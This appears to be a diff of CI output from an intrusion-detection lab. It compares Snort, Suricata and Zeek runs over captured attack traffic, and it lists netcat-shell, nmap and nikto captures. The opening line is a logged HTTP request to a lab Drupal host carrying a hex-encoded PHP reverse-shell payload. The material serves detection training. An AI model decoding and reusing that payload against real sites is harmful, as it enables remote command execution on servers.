2d3129293b0a20202020202020207d20656c736520696620287375627374722824632c302c3429203d3d20277175697427207c7c207375627374722824632c302c3429203d3d2027657869742729207b0a20202020202020202020627265616b3b0a20202020202020207d656c73657b0a20202020202020202020246f75743d644d6a436a6c684a79594d456a75287375627374722824632c302c2d3129293b0a20202020202020202020696628246f75743d3d3d66616c7365297b0a2020202020202020202020206677726974652824732c246e6f66756e6373293b0a202020202020202020202020627265616b3b0a202020202020202020207d0a20202020202020207d0a20202020202020206677726974652824732c246f7574293b0a2020202020207d0a20202020202066636c6f7365282473293b0a202020207d656c73657b0a20202020202024733d40736f636b65745f6372656174652841465f494e45542c534f434b5f53545245414d2c534f4c5f544350293b0a20202020202040736f636b65745f636f6e6e6563742824732c246970616464722c24706f7274293b0a20202020202040736f636b65745f77726974652824732c22736f636b65745f63726561746522293b0a2020202020207768696c652824633d40736f636b65745f726561642824732c3230343829297b0a2020202020202020246f7574203d2027273b0a20202020202020206966287375627374722824632c302c3329203d3d202763642027297b0a202020202020202020206368646972287375627374722824632c332c2d3129293b0a20202020202020207d20656c736520696620287375627374722824632c302c3429203d3d20277175697427207c7c207375627374722824632c302c3429203d3d2027657869742729207b0a20202020202020202020627265616b3b0a20202020202020207d656c73657b0a20202020202020202020246f75743d644d6a436a6c684a79594d456a75287375627374722824632c302c2d3129293b0a20202020202020202020696628246f75743d3d3d66616c7365297b0a20202020202020202020202040736f636b65745f77726974652824732c246e6f66756e6373293b0a202020202020202020202020627265616b3b0a202020202020202020207d0a20202020202020207d0a202020202020202040736f636b65745f77726974652824732c246f75742c7374726c656e28246f757429293b0a2020202020207d0a20202020202040736f636b65745f636c6f7365282473293b0a202020207d0a"));'&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	47	12746	200	OK	-	-	(empty)	-	-	-	FMvG0odaLT5QMSEz9	-	text/plain	FmQqP11AylEbYVlq6j	-	text/html
+1798319844.945192	CMFQRL2fgkaAG5Knze	192.168.56.10	35391	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-uPdfp7v2fyzjDeqoMvaYIvjjk2TuTIXyedpRlKURXkM	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	62	1370	200	OK	-	-	(empty)	-	-	-	F9q0aS23iZ4d7HXIp6	-	text/plain	FgojS719VQj5R7Ud31	-	text/json
 ### preserve outputs
--rw-r--r-- 1 root root 35823 Dec 26 20:17 loaded_scripts.log
--rw-r--r-- 1 root root  1533 Dec 26 20:17 notice.log
--rw-r--r-- 1 root root  1384 Dec 26 20:17 ntlm.log
--rw-r--r-- 1 root root   278 Dec 26 20:17 packet_filter.log
--rw-r--r-- 1 root root   398 Dec 26 20:17 reporter.log
--rw-r--r-- 1 root root  1391 Dec 26 20:17 smb_mapping.log
--rw-r--r-- 1 root root     0 Dec 26 20:17 snort-run.log
--rw-r--r-- 1 root root  1566 Dec 26 20:17 software.log
--rw-r--r-- 1 root root   920 Dec 26 20:17 ssh.log
--rw-r--r-- 1 root root  1038 Dec 26 20:17 stats.log
--rw-r--r-- 1 root root  3003 Dec 26 20:17 suricata-run.log
--rw-r--r-- 1 root root   171 Dec 26 20:17 zeek-run.log
+-rw-r--r-- 1 root root 35823 Dec 26 21:26 loaded_scripts.log
+-rw-r--r-- 1 root root  1717 Dec 26 21:26 notice.log
+-rw-r--r-- 1 root root  1382 Dec 26 21:26 ntlm.log
+-rw-r--r-- 1 root root   278 Dec 26 21:26 packet_filter.log
+-rw-r--r-- 1 root root   399 Dec 26 21:26 reporter.log
+-rw-r--r-- 1 root root  1389 Dec 26 21:26 smb_mapping.log
+-rw-r--r-- 1 root root     0 Dec 26 21:26 snort-run.log
+-rw-r--r-- 1 root root  1611 Dec 26 21:26 software.log
+-rw-r--r-- 1 root root   920 Dec 26 21:26 ssh.log
+-rw-r--r-- 1 root root  1141 Dec 26 21:26 stats.log
+-rw-r--r-- 1 root root  3004 Dec 26 21:26 suricata-run.log
+-rw-r--r-- 1 root root   172 Dec 26 21:26 zeek-run.log
 bash: /tmp/zeek-txt.sh: No such file or directory
 chmod: cannot access '/tmp/ids2/logs-zeek.txt': No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
@@ -322,26 +324,26 @@ scp: /tmp/ids2/logs-zeek.txt: No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
 scp: /tmp/ids2/logs-zeek.txt: No such file or directory
 [rget sens /tmp/ids2/logs-zeek.txt failed]
--rw-rw-r-- 1 lab lab 17846 Dec 26 20:18 /tmp/ids2-zeek.tgz
+-rw-rw-r-- 1 lab lab 18705 Dec 26 21:27 /tmp/ids2-zeek.tgz
 artifacts/ids/Part2:
 total 44
--rw-r--r-- 1 runner runner  6081 Dec 26 20:17 alerts-snort.txt
--rw-r--r-- 1 runner runner     0 Dec 26 20:17 alerts-suricata.txt
--rw-r--r-- 1 runner runner  6216 Dec 26 19:46 replay-snort.txt
--rw-r--r-- 1 runner runner  7643 Dec 26 19:46 replay-suricata.txt
--rw-r--r-- 1 runner runner 17846 Dec 26 20:18 zeek-logs.tgz
+-rw-r--r-- 1 runner runner  6081 Dec 26 21:26 alerts-snort.txt
+-rw-r--r-- 1 runner runner     0 Dec 26 21:26 alerts-suricata.txt
+-rw-r--r-- 1 runner runner  6081 Dec 26 20:47 replay-snort.txt
+-rw-r--r-- 1 runner runner  7653 Dec 26 20:47 replay-suricata.txt
+-rw-r--r-- 1 runner runner 18705 Dec 26 21:27 zeek-logs.tgz
 
 artifacts/pcaps:
-total 24000
--rw-r--r-- 1 runner runner      558 Dec 26 20:04 part1-netcat-shell.txt
--rw-r--r-- 1 runner runner     5259 Dec 26 20:04 part1-netcat.pcap
--rw-r--r-- 1 runner runner     2272 Dec 26 20:03 part1-nmap-scan.txt
--rw-r--r-- 1 runner runner   245699 Dec 26 20:03 part1-nmap.pcap
--rw-r--r-- 1 runner runner  1738807 Dec 26 20:18 part2-attacks.pcap
--rw-r--r-- 1 runner runner 22558032 Dec 26 19:46 part4-custom-attack.pcap
--rw-r--r-- 1 runner runner     4127 Dec 26 19:46 part4-nikto.txt
--rw-r--r-- 1 runner runner      761 Dec 26 19:46 part4-nmap-scan.txt
+total 31836
+-rw-r--r-- 1 runner runner      558 Dec 26 21:09 part1-netcat-shell.txt
+-rw-r--r-- 1 runner runner     6653 Dec 26 21:09 part1-netcat.pcap
+-rw-r--r-- 1 runner runner     2270 Dec 26 21:08 part1-nmap-scan.txt
+-rw-r--r-- 1 runner runner   244659 Dec 26 21:08 part1-nmap.pcap
+-rw-r--r-- 1 runner runner  9792513 Dec 26 21:27 part2-attacks.pcap
+-rw-r--r-- 1 runner runner 22530810 Dec 26 20:47 part4-custom-attack.pcap
+-rw-r--r-- 1 runner runner     4127 Dec 26 20:47 part4-nikto.txt
+-rw-r--r-- 1 runner runner      760 Dec 26 20:47 part4-nmap-scan.txt
 ### offline replay of the part 2 capture against the same rules
-/home/runner/work/_temp/8bff4745-2720-45d1-8412-0126a136e253.sh: line 42: /tmp/rep2/alert: No such file or directory
-/home/runner/work/_temp/8bff4745-2720-45d1-8412-0126a136e253.sh: line 42: /tmp/rep2/fast.log: No such file or directory
+/home/runner/work/_temp/ca8a09e8-699a-437a-ad4d-f62d484ae49a.sh: line 42: /tmp/rep2/alert: No such file or directory
+/home/runner/work/_temp/ca8a09e8-699a-437a-ad4d-f62d484ae49a.sh: line 42: /tmp/rep2/fast.log: No such file or directory
 snort_replay=0 suricata_replay=0
